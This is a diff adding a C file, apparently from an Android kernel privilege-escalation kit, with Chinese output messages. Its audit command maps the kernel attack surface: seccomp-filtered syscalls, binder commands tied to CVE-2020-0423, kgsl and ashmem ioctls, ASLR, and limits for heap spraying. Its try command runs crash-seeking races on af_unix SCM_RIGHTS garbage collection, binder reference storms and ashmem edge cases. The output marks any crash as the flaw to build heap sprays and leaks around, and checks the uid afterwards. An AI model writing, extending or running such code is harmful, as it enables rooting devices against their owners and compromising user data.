@@ -1,0 +1,741 @@
+#include "kit.h"
+#include <signal.h>
+#include <sys/resource.h>
+#include <sys/syscall.h>
+#include <sys/un.h>
+#include <sys/wait.h>
+#include <time.h>
+
+extern volatile int g_stop;
+extern int g_pipe;
+
+static void rep(const char *fmt, ...) {
+    if (g_pipe < 0) return;
+    char buf[600];
+    va_list ap;
+    va_start(ap, fmt);
+    int n = vsnprintf(buf, sizeof(buf), fmt, ap);
+    va_end(ap);
+    if (n <= 0) return;
+    size_t len = (size_t)n < sizeof(buf) ? (size_t)n : sizeof(buf) - 1;
+    size_t off = 0;
+    while (off < len) {
+        ssize_t w = write(g_pipe, buf + off, len - off);
+        if (w <= 0) return;
+        off += (size_t)w;
+    }
+}
+
+struct sys_probe {
+    const char *name;
+    long nr;
+    int kind;
+};
+
+#define SP_LIST \
+    SP("perf_event_open", __NR_perf_event_open) \
+    SP("bpf", __NR_bpf) \
+    SP("keyctl", __NR_keyctl) \
+    SP("add_key", __NR_add_key) \
+    SP("request_key", __NR_request_key) \
+    SP("ptrace", __NR_ptrace) \
+    SP("process_vm_readv", __NR_process_vm_readv) \
+    SP("process_vm_writev", __NR_process_vm_writev) \
+    SP("mount", __NR_mount) \
+    SP("umount2", __NR_umount2) \
+    SP("setuid", __NR_setuid) \
+    SP("setresuid", __NR_setresuid) \
+    SP("setgid", __NR_setgid) \
+    SP("unshare", __NR_unshare) \
+    SP("setns", __NR_setns) \
+    SP("io_uring_setup", __NR_io_uring_setup) \
+    SP("userfaultfd", __NR_userfaultfd) \
+    SP("memfd_create", __NR_memfd_create) \
+    SP("pidfd_open", __NR_pidfd_open) \
+    SP("open_by_handle_at", __NR_open_by_handle_at) \
+    SP("name_to_handle_at", __NR_name_to_handle_at) \
+    SP("finit_module", __NR_finit_module) \
+    SP("init_module", __NR_init_module) \
+    SP("delete_module", __NR_delete_module) \
+    SP("kexec_load", __NR_kexec_load) \
+    SP("syslog", __NR_syslog) \
+    SP("swapon", __NR_swapon) \
+    SP("acct", __NR_acct) \
+    SP("settimeofday", __NR_settimeofday) \
+    SP("adjtimex", __NR_adjtimex) \
+    SP("sched_setaffinity", __NR_sched_setaffinity) \
+    SP("mmap_kernel_hint", __NR_mmap)
+
+static long call_probe(long nr) {
+    switch (nr) {
+        case __NR_perf_event_open: return syscall(nr, 0L, 0, -1, -1, 0);
+        case __NR_bpf: return syscall(nr, 0L, 0L, 0L);
+        case __NR_keyctl: return syscall(nr, 0L, 0L, 0L, 0L, 0L);
+        case __NR_add_key: return syscall(nr, 0L, 0L, 0L, 0L, 0L);
+        case __NR_request_key: return syscall(nr, 0L, 0L, 0L, 0L);
+        case __NR_ptrace: return syscall(nr, 0L, 0L, 0L, 0L);
+        case __NR_process_vm_readv: return syscall(nr, -1L, 0L, 0L, 0L, 0L);
+        case __NR_process_vm_writev: return syscall(nr, -1L, 0L, 0L, 0L, 0L);
+        case __NR_mount: return syscall(nr, 0L, 0L, 0L, 0L, 0L);
+        case __NR_umount2: return syscall(nr, 0L, 0L);
+        case __NR_setuid: return syscall(nr, 0L);
+        case __NR_setresuid: return syscall(nr, 0L, 0L, 0L);
+        case __NR_setgid: return syscall(nr, 0L);
+        case __NR_unshare: return syscall(nr, 0L);
+        case __NR_setns: return syscall(nr, -1L, 0L);
+        case __NR_io_uring_setup: return syscall(nr, 1L, 0L);
+        case __NR_userfaultfd: return syscall(nr, 0L);
+        case __NR_memfd_create: return syscall(nr, (long)"kit", 0L);
+        case __NR_pidfd_open: return syscall(nr, (long)getpid(), 0L);
+        case __NR_open_by_handle_at: return syscall(nr, -1L, 0L, 0L);
+        case __NR_name_to_handle_at: return syscall(nr, -1L, 0L, 0L, 0L);
+        case __NR_finit_module: return syscall(nr, -1L, 0L, 0L);
+        case __NR_init_module: return syscall(nr, 0L, 0L, 0L);
+        case __NR_delete_module: return syscall(nr, (long)"x", 0L);
+        case __NR_kexec_load: return syscall(nr, 0L, 0L, 0L, 0L);
+        case __NR_syslog: return syscall(nr, 3L, 0L, 0L);
+        case __NR_swapon: return syscall(nr, 0L, 0L);
+        case __NR_acct: return syscall(nr, 0L);
+        case __NR_settimeofday: return syscall(nr, 0L, 0L);
+        case __NR_adjtimex: return syscall(nr, 0L);
+        case __NR_sched_setaffinity: return syscall(nr, 0L, 0L, 0L);
+        default: return -999;
+    }
+}
+
+static const char *verdict(long r, int err) {
+    if (r >= 0) return "PASS";
+    if (err == EPERM || err == EACCES) return "BLOCKED";
+    if (err == ENOSYS) return "NOSYS";
+    return "OPEN";
+}
+
+struct binder_version_local {
+    int32_t protocol_version;
+};
+
+struct binder_write_read_local {
+    int64_t write_size;
+    int64_t write_consumed;
+    uint64_t write_buffer;
+    int64_t read_size;
+    int64_t read_consumed;
+    uint64_t read_buffer;
+};
+
+#define BINDER_VERSION_CODE 0xC0046209
+#define BINDER_WRITE_READ_CODE 0xC0306201
+
+static int binder_cmd(int fd, uint32_t cmd, uint64_t arg, int *err_out) {
+    uint32_t wb[4];
+    wb[0] = cmd;
+    wb[1] = 0;
+    wb[2] = (uint32_t)(arg & 0xffffffffULL);
+    wb[3] = (uint32_t)(arg >> 32);
+    struct binder_write_read_local bwr;
+    memset(&bwr, 0, sizeof(bwr));
+    bwr.write_size = (int64_t)(sizeof(uint32_t) * (cmd == 0x0000631aU ? 4 : 2));
+    bwr.write_buffer = (uint64_t)(uintptr_t)wb;
+    int r = ioctl(fd, BINDER_WRITE_READ_CODE, &bwr);
+    if (err_out) *err_out = errno;
+    return r;
+}
+
+static void audit_seccomp(void) {
+    out_printf("--- 方向 1 · 系统调用过滤面（决定哪些技术路线物理可行）---\n");
+    static struct sys_probe list[] = {
+#define SP(n, nr) { n, nr, 0 },
+        SP_LIST
+#undef SP
+    };
+    int n = (int)(sizeof(list) / sizeof(list[0]));
+    int blocked = 0, open_ = 0, nosys = 0, pass = 0;
+    for (int i = 0; i < n; i++) {
+        errno = 0;
+        long r = call_probe(list[i].nr);
+        int e = errno;
+        const char *v = verdict(r, e);
+        if (!strcmp(v, "BLOCKED")) blocked++;
+        else if (!strcmp(v, "OPEN")) open_++;
+        else if (!strcmp(v, "NOSYS")) nosys++;
+        else pass++;
+        out_printf("  %-18s nr=%-4ld %-7s ret=%-4ld errno=%s\n", list[i].name, list[i].nr, v, r, r < 0 ? strerror(e) : "none");
+    }
+    out_printf("  小结：放行(到内核) %d 条 / 被拦 %d 条 / 未实现 %d 条 / 直接成功 %d 条\n", open_, blocked, nosys, pass);
+}
+
+static void audit_binder(void) {
+    out_printf("--- 方向 2 · binder 命令面（CVE-2020-0423 所在一族）---\n");
+    int fd = open("/dev/binder", O_RDWR | O_CLOEXEC);
+    if (fd < 0) {
+        out_printf("  open /dev/binder 失败: %s\n", strerror(errno));
+        return;
+    }
+    struct binder_version_local v;
+    memset(&v, 0, sizeof(v));
+    if (ioctl(fd, BINDER_VERSION_CODE, &v) == 0) out_printf("  BINDER_VERSION protocol=%d\n", (int)v.protocol_version);
+    static const struct { const char *n; uint32_t c; } cmds[] = {
+        { "BC_ENTER_LOOPER", 0x0000630cU },
+        { "BC_INCREFS h0", 0x00007204U },
+        { "BC_ACQUIRE h0", 0x00007205U },
+        { "BC_RELEASE h0", 0x00007206U },
+        { "BC_DECREFS h0", 0x00007207U },
+        { "BC_INCREFS_DONE", 0x00007208U },
+        { "BC_ACQUIRE_DONE", 0x00007209U },
+        { "BC_FREE_BUFFER", 0x0000720bU },
+        { "BC_DEAD_BINDER_DONE", 0x00007216U },
+        { "BC_EXIT_LOOPER", 0x0000630dU }
+    };
+    for (int i = 0; i < (int)(sizeof(cmds) / sizeof(cmds[0])); i++) {
+        int e = 0;
+        int r = binder_cmd(fd, cmds[i].c, 0, &e);
+        out_printf("  %-20s ret=%-3d errno=%s\n", cmds[i].n, r, r < 0 ? strerror(e) : "none");
+    }
+    close(fd);
+}
+
+static void audit_kgsl(void) {
+    out_printf("--- 方向 3 · kgsl 图形驱动（sysfs 全拒，但节点本身可开）---\n");
+    int fd = open("/dev/kgsl-3d0", O_RDWR | O_NONBLOCK);
+    if (fd < 0) {
+        out_printf("  open 失败: %s\n", strerror(errno));
+        return;
+    }
+    uint32_t ver[4];
+    memset(ver, 0, sizeof(ver));
+    if (ioctl(fd, 0xC0100900UL, ver) == 0) {
+        out_printf("  GET_VERSION drv=%u.%u dev=%u.%u\n", ver[0], ver[1], ver[2], ver[3]);
+    } else {
+        out_printf("  GET_VERSION 失败: %s\n", strerror(errno));
+    }
+    unsigned int flags = 0;
+    if (ioctl(fd, 0x80040901UL, &flags) == 0) out_printf("  GET_FLAGS 0x%08x\n", flags);
+    else out_printf("  GET_FLAGS 失败: %s\n", strerror(errno));
+    static const unsigned int types[] = { 1, 6, 7, 8, 9, 12, 13, 14, 15, 16, 17, 18 };
+    for (int i = 0; i < (int)(sizeof(types) / sizeof(types[0])); i++) {
+        struct {
+            uint32_t type;
+            uint32_t pad;
+            void *value;
+            size_t size;
+        } gp;
+        unsigned char buf[128];
+        memset(&gp, 0, sizeof(gp));
+        memset(buf, 0, sizeof(buf));
+        gp.type = types[i];
+        gp.value = buf;
+        gp.size = sizeof(buf);
+        if (ioctl(fd, 0xC0180902UL, &gp) == 0) {
+            out_printf("  prop type=%-2u ok size=%-3zu head=%02x%02x%02x%02x\n", types[i], gp.size, buf[0], buf[1], buf[2], buf[3]);
+        } else {
+            out_printf("  prop type=%-2u 失败: %s\n", types[i], strerror(errno));
+        }
+    }
+    close(fd);
+}
+
+static void audit_ashmem(void) {
+    out_printf("--- 方向 4 · ashmem 共享内存节点 ---\n");
+    int fd = open("/dev/ashmem", O_RDWR);
+    if (fd < 0) {
+        out_printf("  open 失败: %s\n", strerror(errno));
+        return;
+    }
+    char nm[64];
+    strcpy(nm, "kit");
+    if (ioctl(fd, _IOW(0x77, 1, char *), nm) == 0) out_printf("  SET_NAME ok\n");
+    else out_printf("  SET_NAME 失败: %s\n", strerror(errno));
+    memset(nm, 0, sizeof(nm));
+    if (ioctl(fd, _IOR(0x77, 2, char *), nm) == 0) out_printf("  GET_NAME ok len=%zu\n", strlen(nm));
+    else out_printf("  GET_NAME 失败: %s\n", strerror(errno));
+    if (ioctl(fd, _IOW(0x77, 3, size_t), (size_t)4096) == 0) out_printf("  SET_SIZE 4096 ok\n");
+    else out_printf("  SET_SIZE 失败: %s\n", strerror(errno));
+    if (ioctl(fd, _IOW(0x77, 3, size_t), (size_t)0x7ffffff0UL) == 0) out_printf("  SET_SIZE 0x7ffffff0 ok\n");
+    else out_printf("  SET_SIZE 2G 失败: %s\n", strerror(errno));
+    if (ioctl(fd, _IOW(0x77, 4, size_t), (size_t)0) == 0) out_printf("  PIN ok\n");
+    else out_printf("  PIN 失败: %s\n", strerror(errno));
+    if (ioctl(fd, _IOW(0x77, 5, size_t), (size_t)0) == 0) out_printf("  UNPIN ok\n");
+    else out_printf("  UNPIN 失败: %s\n", strerror(errno));
+    if (ioctl(fd, _IO(0x77, 9), 0) == 0) out_printf("  PURGE_ALL ok\n");
+    else out_printf("  PURGE_ALL 失败: %s\n", strerror(errno));
+    close(fd);
+}
+
+static void audit_aslr(void) {
+    out_printf("--- 方向 5 · ASLR / 地址随机化可判性 ---\n");
+    void *a = mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    void *b = mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    void *c = mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    out_printf("  mmap 三连: %p %p %p\n", a, b, c);
+    if (a != MAP_FAILED && b != MAP_FAILED) {
+        out_printf("  相邻差=%ld 低 16 位=0x%04lx 说明用户态 ASLR %s\n",
+                  (long)((char *)b - (char *)a), (unsigned long)((uintptr_t)a & 0xffff),
+                  (((uintptr_t)a & 0xffff) == 0) ? "页对齐但高熵" : "高熵");
+    }
+    int fd = open("/proc/self/maps", O_RDONLY);
+    if (fd >= 0) {
+        char buf[256];
+        ssize_t n = read(fd, buf, sizeof(buf) - 1);
+        close(fd);
+        if (n > 0) {
+            buf[n] = 0;
+            char *nl = strchr(buf, '\n');
+            if (nl) *nl = 0;
+            out_printf("  maps 首行: %s\n", buf);
+        }
+    }
+    out_printf("  注：内核段地址不可读（kptr_restrict/kallsyms 全拒），内核 KASLR 只能靠后续泄漏面判定。\n");
+}
+
+static void audit_limits(void) {
+    out_printf("--- 方向 6 · 资源与配额（决定堆喷规模上限）---\n");
+    struct rlimit rl;
+    if (getrlimit(RLIMIT_NOFILE, &rl) == 0) out_printf("  NOFILE cur=%ld max=%ld\n", (long)rl.rlim_cur, (long)rl.rlim_max);
+    if (getrlimit(RLIMIT_AS, &rl) == 0) out_printf("  AS     cur=%ld max=%ld\n", (long)rl.rlim_cur, (long)rl.rlim_max);
+    if (getrlimit(RLIMIT_MEMLOCK, &rl) == 0) out_printf("  MEMLOCK cur=%ld max=%ld\n", (long)rl.rlim_cur, (long)rl.rlim_max);
+    long pages = sysconf(_SC_PHYS_PAGES);
+    long psz = sysconf(_SC_PAGESIZE);
+    if (pages > 0 && psz > 0) out_printf("  物理内存 %ld MB\n", (pages * psz) / (1024 * 1024));
+}
+
+int cmd_audit(int argc, char **argv) {
+    out_printf("=== 全向诊断 · 七面一次跑完 ===\n");
+    char env[256];
+    env_line(env, sizeof(env));
+    out_printf("%s\n", env);
+    audit_seccomp();
+    audit_binder();
+    audit_kgsl();
+    audit_ashmem();
+    audit_aslr();
+    audit_limits();
+    out_printf("--- 方向 7 · 已确认的 /proc · /sys 拒绝面 ---\n");
+    out_printf("  kallsyms/config.gz/modules/slabinfo/kmsg/version/cmdline 全部 Permission denied（v0.3 起反复确认，不再重测）\n");
+    out_printf("可用面清单：unix socket 全功能 · binder 读写 · kgsl 节点可开 · ashmem 节点可开 · /proc/net/unix 可读\n");
+    out_printf("=== 全向诊断结束 ===\n");
+    return 0;
+}
+
+static int send_fd(int sock, int fd, int len) {
+    static char data[4096];
+    char cbuf[CMSG_SPACE(sizeof(int))];
+    if (len < 16) len = 16;
+    if (len > (int)sizeof(data)) len = (int)sizeof(data);
+    memset(data, 'F', (size_t)len);
+    memset(cbuf, 0, sizeof(cbuf));
+    struct iovec iov;
+    iov.iov_base = data;
+    iov.iov_len = (size_t)len;
+    struct msghdr m;
+    memset(&m, 0, sizeof(m));
+    m.msg_iov = &iov;
+    m.msg_iovlen = 1;
+    m.msg_control = cbuf;
+    m.msg_controllen = sizeof(cbuf);
+    struct cmsghdr *c = CMSG_FIRSTHDR(&m);
+    c->cmsg_level = SOL_SOCKET;
+    c->cmsg_type = SCM_RIGHTS;
+    c->cmsg_len = CMSG_LEN(sizeof(int));
+    memcpy(CMSG_DATA(c), &fd, sizeof(fd));
+    return (int)sendmsg(sock, &m, MSG_DONTWAIT | MSG_NOSIGNAL);
+}
+
+static int take_fd(int sock, int flags) {
+    static char data[1024];
+    char cbuf[CMSG_SPACE(sizeof(int) * 4)];
+    struct iovec iov;
+    iov.iov_base = data;
+    iov.iov_len = sizeof(data);
+    struct msghdr m;
+    memset(&m, 0, sizeof(m));
+    m.msg_iov = &iov;
+    m.msg_iovlen = 1;
+    m.msg_control = cbuf;
+    m.msg_controllen = sizeof(cbuf);
+    int r = (int)recvmsg(sock, &m, flags | MSG_DONTWAIT | MSG_CMSG_CLOEXEC);
+    if (r < 0) return -1;
+    for (struct cmsghdr *c = CMSG_FIRSTHDR(&m); c != NULL; c = CMSG_NXTHDR(&m, c)) {
+        if (c->cmsg_level == SOL_SOCKET && c->cmsg_type == SCM_RIGHTS) {
+            int fd;
+            memcpy(&fd, CMSG_DATA(c), sizeof(int));
+            return fd;
+        }
+    }
+    return -1;
+}
+
+struct tstat {
+    volatile long a;
+    volatile long b;
+    volatile long c;
+};
+
+static void *t_gc_pair(void *arg) {
+    struct tstat *s = (struct tstat *)arg;
+    while (!g_stop) {
+        int sv[2];
+        if (socketpair(AF_UNIX, SOCK_DGRAM, 0, sv) != 0) {
+            usleep(1000);
+            continue;
+        }
+        fcntl(sv[0], F_SETFL, fcntl(sv[0], F_GETFL) | O_NONBLOCK);
+        fcntl(sv[1], F_SETFL, fcntl(sv[1], F_GETFL) | O_NONBLOCK);
+        send_fd(sv[0], sv[1], 256);
+        close(sv[1]);
+        close(sv[0]);
+        s->a++;
+    }
+    return NULL;
+}
+
+static void *t_send_hold(void *arg) {
+    struct tstat *s = (struct tstat *)arg;
+    int sv[2];
+    if (socketpair(AF_UNIX, SOCK_DGRAM, 0, sv) != 0) return NULL;
+    fcntl(sv[0], F_SETFL, fcntl(sv[0], F_GETFL) | O_NONBLOCK);
+    fcntl(sv[1], F_SETFL, fcntl(sv[1], F_GETFL) | O_NONBLOCK);
+    while (!g_stop) {
+        if (send_fd(sv[0], sv[1], 256) >= 0) s->b++;
+        int d = take_fd(sv[1], 0);
+        if (d >= 0) close(d);
+    }
+    close(sv[0]);
+    close(sv[1]);
+    return NULL;
+}
+
+static void task_unix_storm(int sec) {
+    struct tstat s;
+    memset(&s, 0, sizeof(s));
+    g_stop = 0;
+    pthread_t a, b, c;
+    pthread_create(&a, NULL, t_gc_pair, &s);
+    pthread_create(&b, NULL, t_gc_pair, &s);
+    pthread_create(&c, NULL, t_send_hold, &s);
+    for (int i = 0; i < sec; i++) {
+        sleep(1);
+        rep("    t=%ds gc_pairs=%ld send=%ld\n", i + 1, s.a, s.b);
+    }
+    g_stop = 1;
+    pthread_join(a, NULL);
+    pthread_join(b, NULL);
+    pthread_join(c, NULL);
+    rep("    end gc_pairs=%ld send=%ld\n", s.a, s.b);
+}
+
+static void task_peek_alive(int sec) {
+    g_stop = 0;
+    long cyc = 0, ok = 0, bad = 0;
+    time_t t0 = time(NULL);
+    int hold[64];
+    int n = 0;
+    while ((long)(time(NULL) - t0) < sec) {
+        int sv[2];
+        if (socketpair(AF_UNIX, SOCK_DGRAM, 0, sv) != 0) break;
+        fcntl(sv[0], F_SETFL, fcntl(sv[0], F_GETFL) | O_NONBLOCK);
+        fcntl(sv[1], F_SETFL, fcntl(sv[1], F_GETFL) | O_NONBLOCK);
+        cyc++;
+        send_fd(sv[0], sv[1], 256);
+        send_fd(sv[1], sv[0], 256);
+        int d = take_fd(sv[1], MSG_PEEK);
+        if (d >= 0) hold[n++] = d;
+        close(sv[0]);
+        close(sv[1]);
+        if (n >= 64) {
+            for (int i = 0; i < n; i++) {
+                struct sockaddr_un sa;
+                socklen_t sl = sizeof(sa);
+                if (getsockname(hold[i], (struct sockaddr *)&sa, &sl) == 0) ok++;
+                else bad++;
+                close(hold[i]);
+            }
+            n = 0;
+        }
+    }
+    rep("    cyc=%ld touch_ok=%ld touch_bad=%ld\n", cyc, ok, bad);
+}
+
+static void task_peek_stale(int sec) {
+    long cyc = 0, bad = 0, ok = 0;
+    time_t t0 = time(NULL);
+    while ((long)(time(NULL) - t0) < sec) {
+        int sv[2];
+        if (socketpair(AF_UNIX, SOCK_DGRAM, 0, sv) != 0) break;
+        fcntl(sv[0], F_SETFL, fcntl(sv[0], F_GETFL) | O_NONBLOCK);
+        fcntl(sv[1], F_SETFL, fcntl(sv[1], F_GETFL) | O_NONBLOCK);
+        cyc++;
+        send_fd(sv[0], sv[1], 256);
+        send_fd(sv[1], sv[0], 256);
+        int d = take_fd(sv[1], MSG_PEEK);
+        if (d >= 0) close(d);
+        close(sv[0]);
+        close(sv[1]);
+        for (int i = 0; i < 8; i++) {
+            int x[2];
+            if (socketpair(AF_UNIX, SOCK_DGRAM, 0, x) == 0) {
+                send_fd(x[0], x[1], 256);
+                struct sockaddr_un sa;
+                socklen_t sl = sizeof(sa);
+                if (getsockname(x[1], (struct sockaddr *)&sa, &sl) == 0) ok++;
+                else bad++;
+                close(x[0]);
+                close(x[1]);
+            }
+        }
+    }
+    rep("    cyc=%ld reuse_ok=%ld reuse_bad=%ld\n", cyc, ok, bad);
+}
+
+static void task_connect_close(int sec) {
+    int lfd = socket(AF_UNIX, SOCK_STREAM, 0);
+    char name[64];
+    name[0] = 0;
+    snprintf(name + 1, sizeof(name) - 2, "kt%d", (int)getpid());
+    int len = 1 + (int)strlen(name + 1) + 1;
+    struct sockaddr_un sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sun_family = AF_UNIX;
+    memcpy(sa.sun_path, name, (size_t)len);
+    int bound = bind(lfd, (struct sockaddr *)&sa, (socklen_t)(offsetof(struct sockaddr_un, sun_path) + len)) == 0;
+    if (!bound || listen(lfd, 1024) != 0) {
+        rep("    listener 失败: %s\n", strerror(errno));
+        if (lfd >= 0) close(lfd);
+        return;
+    }
+    fcntl(lfd, F_SETFL, fcntl(lfd, F_GETFL) | O_NONBLOCK);
+    g_stop = 0;
+    struct tstat st;
+    memset(&st, 0, sizeof(st));
+    pthread_t g1, g2;
+    pthread_create(&g1, NULL, t_gc_pair, &st);
+    pthread_create(&g2, NULL, t_gc_pair, &st);
+    long conn = 0, acc = 0;
+    time_t t0 = time(NULL);
+    while ((long)(time(NULL) - t0) < sec) {
+        int s = socket(AF_UNIX, SOCK_STREAM, 0);
+        if (s >= 0) {
+            fcntl(s, F_SETFL, fcntl(s, F_GETFL) | O_NONBLOCK);
+            if (connect(s, (struct sockaddr *)&sa, (socklen_t)(offsetof(struct sockaddr_un, sun_path) + len)) == 0) conn++;
+            close(s);
+        }
+        for (int i = 0; i < 4; i++) {
+            int a = accept(lfd, NULL, NULL);
+            if (a < 0) break;
+            close(a);
+            acc++;
+        }
+    }
+    g_stop = 1;
+    pthread_join(g1, NULL);
+    pthread_join(g2, NULL);
+    close(lfd);
+    rep("    conn=%ld accept=%ld gc_pairs=%ld\n", conn, acc, st.a);
+}
+
+static void task_binder_storm(int sec) {
+    int fd = open("/dev/binder", O_RDWR);
+    if (fd < 0) {
+        rep("    open binder 失败: %s\n", strerror(errno));
+        return;
+    }
+    struct binder_write_read_local bwr;
+    uint32_t wb[4];
+    wb[0] = 0x0000630cU;
+    wb[1] = 0;
+    memset(&bwr, 0, sizeof(bwr));
+    bwr.write_size = 8;
+    bwr.write_buffer = (uint64_t)(uintptr_t)wb;
+    ioctl(fd, BINDER_WRITE_READ_CODE, &bwr);
+    long n = 0, err = 0;
+    time_t t0 = time(NULL);
+    uint32_t seqs[4] = { 0x00007205U, 0x00007206U, 0x00007204U, 0x00007207U };
+    while ((long)(time(NULL) - t0) < sec) {
+        for (int i = 0; i < 4; i++) {
+            wb[0] = seqs[i];
+            wb[1] = 0;
+            memset(&bwr, 0, sizeof(bwr));
+            bwr.write_size = 8;
+            bwr.write_buffer = (uint64_t)(uintptr_t)wb;
+            if (ioctl(fd, BINDER_WRITE_READ_CODE, &bwr) < 0) err++;
+            n++;
+        }
+        wb[0] = 0x0000720bU;
+        wb[1] = 0;
+        wb[2] = 0;
+        wb[3] = 0;
+        memset(&bwr, 0, sizeof(bwr));
+        bwr.write_size = 16;
+        bwr.write_buffer = (uint64_t)(uintptr_t)wb;
+        if (ioctl(fd, BINDER_WRITE_READ_CODE, &bwr) < 0) err++;
+        n++;
+    }
+    close(fd);
+    rep("    binder_cmds=%ld errors=%ld\n", n, err);
+}
+
+static void task_ashmem_edge(int sec) {
+    long n = 0, ok = 0;
+    time_t t0 = time(NULL);
+    while ((long)(time(NULL) - t0) < sec) {
+        int fd = open("/dev/ashmem", O_RDWR);
+        if (fd < 0) break;
+        size_t big = 0x7ffffff0UL;
+        if (ioctl(fd, _IOW(0x77, 3, size_t), big) == 0) {
+            void *p = mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+            if (p != MAP_FAILED) {
+                ok++;
+                munmap(p, 4096);
+            }
+        }
+        ioctl(fd, _IOW(0x77, 4, size_t), (size_t)0x7ffffff0UL);
+        ioctl(fd, _IOW(0x77, 5, size_t), (size_t)0x7ffffff0UL);
+        ioctl(fd, _IO(0x77, 9), 0);
+        close(fd);
+        n++;
+    }
+    rep("    ashmem_loops=%ld mmap_ok=%ld\n", n, ok);
+}
+
+static void task_kgsl_props(int sec) {
+    int fd = open("/dev/kgsl-3d0", O_RDWR | O_NONBLOCK);
+    if (fd < 0) {
+        rep("    open kgsl 失败: %s\n", strerror(errno));
+        return;
+    }
+    long ok = 0, bad = 0;
+    time_t t0 = time(NULL);
+    while ((long)(time(NULL) - t0) < sec) {
+        for (unsigned int t = 1; t <= 24; t++) {
+            struct {
+                uint32_t type;
+                uint32_t pad;
+                void *value;
+                size_t size;
+            } gp;
+            unsigned char buf[256];
+            memset(&gp, 0, sizeof(gp));
+            memset(buf, 0, sizeof(buf));
+            gp.type = t;
+            gp.value = buf;
+            gp.size = sizeof(buf);
+            if (ioctl(fd, 0xC0180902UL, &gp) == 0) ok++;
+            else bad++;
+        }
+    }
+    close(fd);
+    rep("    prop_ok=%ld prop_bad=%ld\n", ok, bad);
+}
+
+int cmd_try(int argc, char **argv) {
+    int sec = (argc > 1) ? atoi(argv[1]) : 60;
+    if (sec < 20) sec = 60;
+    if (sec > 600) sec = 600;
+    int per = sec / 6;
+    if (per < 2) per = 2;
+    g_stop = 0;
+
+    out_printf("=== 全向尝试 · 六条候选链一次跑完（全部隔离在子进程）===\n");
+    out_printf("T1 af_unix 垃圾环 close 风暴 + SCM_RIGHTS 插入\n");
+    out_printf("T2 af_unix MSG_PEEK 取 fd 后保活再核对\n");
+    out_printf("T3 af_unix MSG_PEEK 取 fd 后立刻丢弃再触发 gc\n");
+    out_printf("T4 af_unix connect 与 close 同机交错\n");
+    out_printf("T5 binder 命令风暴（0423 一族）\n");
+    out_printf("T6 ashmem 边界 ioctl\n");
+    out_printf("每项 %d 秒，合计约 %d 秒。任何一项把子进程打崩，父进程会指名道姓报出来。\n", per, per * 6);
+
+    int pfd[2];
+    if (pipe(pfd) != 0) {
+        out_printf("pipe failed: %s\n", strerror(errno));
+        return 0;
+    }
+    fflush(stdout);
+    pid_t pid = fork();
+    if (pid < 0) {
+        out_printf("fork failed: %s\n", strerror(errno));
+        close(pfd[0]);
+        close(pfd[1]);
+        return 0;
+    }
+    if (pid == 0) {
+        close(pfd[0]);
+        g_pipe = pfd[1];
+        signal(SIGPIPE, SIG_IGN);
+        rep("T1 start af_unix storm sec=%d\n", per);
+        task_unix_storm(per);
+        rep("T1 done\n");
+        rep("T2 start peek alive sec=%d\n", per);
+        task_peek_alive(per);
+        rep("T2 done\n");
+        rep("T3 start peek stale sec=%d\n", per);
+        task_peek_stale(per);
+        rep("T3 done\n");
+        rep("T4 start connect close sec=%d\n", per);
+        task_connect_close(per);
+        rep("T4 done\n");
+        rep("T5 start binder storm sec=%d\n", per);
+        task_binder_storm(per);
+        rep("T5 done\n");
+        rep("T6 start ashmem edge sec=%d\n", per);
+        task_ashmem_edge(per);
+        rep("T6 done\n");
+        rep("T7 start kgsl props sec=%d\n", per);
+        task_kgsl_props(per);
+        rep("T7 done\n");
+        close(pfd[1]);
+        _exit(0);
+    }
+
+    close(pfd[1]);
+    fcntl(pfd[0], F_SETFL, fcntl(pfd[0], F_GETFL) | O_NONBLOCK);
+    out_printf("worker pid=%d 已启动\n", (int)pid);
+
+    int status = 0, killed = 0, done = 0;
+    char buf[8192];
+    char stage[128] = "未开始";
+    while (!done) {
+        for (;;) {
+            ssize_t n = read(pfd[0], buf, sizeof(buf) - 1);
+            if (n <= 0) break;
+            buf[n] = 0;
+            out_printf("%s", buf);
+            char *p = strstr(buf, " start ");
+            if (p && (p - buf) < 8) {
+                int k = 0;
+                while (k < 8 && buf[k] && buf[k] != ' ') {
+                    stage[k] = buf[k];
+                    k++;
+                }
+                stage[k] = 0;
+            }
+        }
+        pid_t w = waitpid(pid, &status, WNOHANG);
+        if (w == pid) {
+            done = 1;
+        } else if (g_stop && !killed) {
+            kill(pid, SIGKILL);
+            killed = 1;
+            waitpid(pid, &status, 0);
+            done = 1;
+        }
+        if (!done) usleep(20000);
+    }
+    for (;;) {
+        ssize_t n = read(pfd[0], buf, sizeof(buf) - 1);
+        if (n <= 0) break;
+        buf[n] = 0;
+        out_printf("%s", buf);
+    }
+    close(pfd[0]);
+
+    if (killed) {
+        out_printf("结论：手动停止，停在 %s\n", stage);
+    } else if (WIFSIGNALED(status)) {
+        out_printf("!!! 崩溃发生在 %s，信号 %d\n", stage, WTERMSIG(status));
+        out_printf("!!! 这条就是缺口所在，下一版围绕它做堆喷与泄漏。\n");
+    } else if (WIFEXITED(status)) {
+        out_printf("六面全部正常退出，没有可用的崩溃点。\n");
+    }
+    out_printf("uid_after=%d\n", (int)getuid());
+    out_printf("alive\n");
+    return 0;
+}
